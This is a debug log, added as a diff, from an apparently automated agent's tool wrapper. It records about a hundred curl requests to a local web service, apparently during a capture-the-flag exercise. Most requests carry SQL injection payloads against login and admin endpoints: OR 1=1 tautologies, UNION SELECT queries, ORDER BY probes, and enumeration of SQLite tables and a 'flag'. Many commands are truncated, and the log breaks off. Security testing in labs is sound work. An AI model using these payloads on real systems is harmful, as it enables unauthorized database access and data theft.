@@ -1,0 +1,1743 @@
+
+[2026-07-07T22:58:01.606908] TUI mode check in _run_local_async
+  command: curl -s http://127.0.0.1:26785/ 2>&1 | head -100
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:58:03.722568] TUI mode check in _run_local_async
+  command: curl -s http://127.0.0.1:26785/api/login?user=admin\&name=test 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:58:05.896169] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/admin?token_id=test" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:58:10.764946] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/admin?token_id='" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:58:14.572198] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/admin?token_id=1" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:58:18.739961] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/admin?token_id=1%20OR%201=1" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:58:22.112958] TUI mode check in _run_local_async
+  command: curl -v "http://127.0.0.1:26785/api/login?user=test&name=test" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:58:25.259968] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin'%20OR%20'1'='1&name=test" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:58:30.485528] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/admin?token_id=1" | cat -A
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:58:34.497652] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:58:37.696115] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:58:42.923435] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'%20OR%20'1'='1" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:58:48.951070] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'%20UNION%20SELECT%201--" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:58:56.682659] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20OR%201=1--" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:59:01.810298] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'--" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:59:06.226805] TUI mode check in _run_local_async
+  command: curl -s -v "http://127.0.0.1:26785/api/login?user=admin&name=test" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:59:11.081121] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:59:16.810003] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:59:22.185660] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:59:26.168658] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:59:30.464926] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%201%20--" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:59:35.380153] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:59:39.597520] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:59:47.462657] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:59:53.647719] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'%20ORDER%20BY%201--" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T22:59:58.370115] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'%20OR%20'1'='1" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:00:05.702456] TUI mode check in _run_local_async
+  command: curl -s -o /dev/null -w "%{http_code}" "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20U
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:00:08.440469] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'%20UNION%20SELECT%20'1'%20--%20" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:00:14.905025] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'%20UNION%20SELECT%20sqlite_version()%
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:00:19.858493] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'%20UNION%20SELECT%20group_concat(tbl_
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:00:28.440431] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'%20UNION%20SELECT%20group_concat(tbl_
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:00:33.346337] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'%20UNION%20SELECT%20group_concat(tbl_
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:00:36.398618] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'%20UNION%20SELECT%20group_concat(tbl_
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:00:43.069205] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'%20UNION%20SELECT%20'1','2'%20--%20" 
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:00:50.316796] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'%20UNION%20SELECT%20group_concat(tbl_
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:00:58.217424] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'%20UNION%20SELECT%20group_concat(tbl_
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:01:03.086492] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'%20UNION%20SELECT%20group_concat(tbl_
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:01:05.242863] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:01:13.177081] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'%20UNION%20SELECT%20group_concat(tbl_
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:01:20.319058] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'%20UNION%20SELECT%20group_concat(name
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:01:36.584603] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'%20UNION%20SELECT%20tbl_name%20FROM%2
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:01:43.579819] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'%20UNION%20SELECT%20'1'%20--%20" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:01:51.709517] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'%20UNION%20SELECT%20tbl_name%20FROM%2
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:02:00.441776] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'%20UNION%20SELECT%20'flag'%20--%20" 2
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:02:08.074711] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'%20UNION%20SELECT%20tbl_name%20FROM%2
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:02:25.612944] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%271%27%20WHERE
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:02:39.186665] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%27exists%27%20
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:02:46.648443] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%271%27%20WHERE
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:02:52.097494] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'%20UNION%20SELECT%20'1'%20FROM%20sqli
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:03:07.168515] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%271%27%20FROM%
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:03:10.801068] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'%20UNION%20SELECT%20sqlite_version()%
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:03:13.933531] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20tbl_name%20FROM
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:03:23.722928] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20name%20FROM%20s
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:03:38.501871] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20tbl_name%20FROM
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:03:50.551730] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%27anything%27%
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:04:03.056070] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20ORDER%20BY%202%20--%20" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:04:09.678861] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%27test%27%20--
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:04:15.175786] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%271%27%20FROM%
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:04:26.232543] TUI mode check in _run_local_async
+  command: curl -v "http://127.0.0.1:26785/api/admin?token_id=1" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:04:38.591352] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%271%27%20FROM%
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:04:42.579659] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%271%27%20FROM%
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:04:47.104099] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%271%27%20FROM%
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:04:50.475851] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%271%27%20FROM%
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:05:01.462362] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/admin?token_id=%27" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:05:10.168012] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin%27%20OR%20%271%27=%271&name=test" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:05:14.661212] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%271%27%20FROM%
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:05:19.480469] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%271%27%20FROM%
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:05:31.923249] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%271%27%20FROM%
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:05:44.413301] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20(SELECT%20tbl_n
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:05:53.832937] TUI mode check in _run_local_async
+  command: curl -s -v "http://127.0.0.1:26785/api/admin?token_id='" 2>&1 | head -30
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:06:13.944364] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20count(*)%20FROM
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:06:16.826092] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20c
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:06:26.814389] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20n
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:06:39.096477] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin%27%20OR%20%271%27=%271&name=test"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:06:59.347351] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20(SELECT%20%27he
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:07:08.972439] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20(
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:07:16.435756] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/admin?token_id='%20OR%20'1'='1" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:07:39.573685] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20t
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:07:55.272043] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:08:08.960687] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin%27%20UNION%20SELECT%20%271%27%20-
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:08:12.577978] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin%27%20UNION%20SELECT%20(SELECT%20g
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:08:16.768530] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin%27%20UNION%20SELECT%20group_conca
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:08:19.320627] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin%27%20UNION%20SELECT%20name%20FROM
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:08:32.297132] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin%27%20UNION%20SELECT%20%271%27%20-
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:08:48.684682] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin%27%20UNION%20SELECT%20%271%27%20F
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:09:12.258785] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin%27%20UNION%20SELECT%20%27a%27%20F
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:09:38.889971] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20(
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:09:54.135785] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:10:04.915472] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin%27%20UNION%20SELECT%20tbl_name%20
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:10:22.287313] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin%27%20UNION%20SELECT%20name%20FROM
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:10:48.049054] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:11:04.316134] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:11:13.830403] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/admin?token_id='%20UNION%20SELECT%20'1'%20--%20" 2
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:11:24.885009] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin%27%20UNION%20SELECT%20(SELECT%20%
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:11:40.297868] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:11:48.766824] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:11:57.165308] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:12:12.093286] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20n
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:12:25.026199] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin%27%20UNION%20SELECT%20(SELECT%20u
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:12:31.639505] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:12:34.223524] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin%27%20UNION%20SELECT%20char(116,10
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:12:36.509215] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin%27%20UNION%20SELECT%20%271%27%20-
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:12:50.360200] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:13:04.871528] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin%27%20UNION%20SELECT%20%27a%27%20-
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:13:39.261640] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=1&name=test" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:14:01.721528] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/admin?token_id=1" | wc -c
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:14:19.273374] TUI mode check in _run_local_async
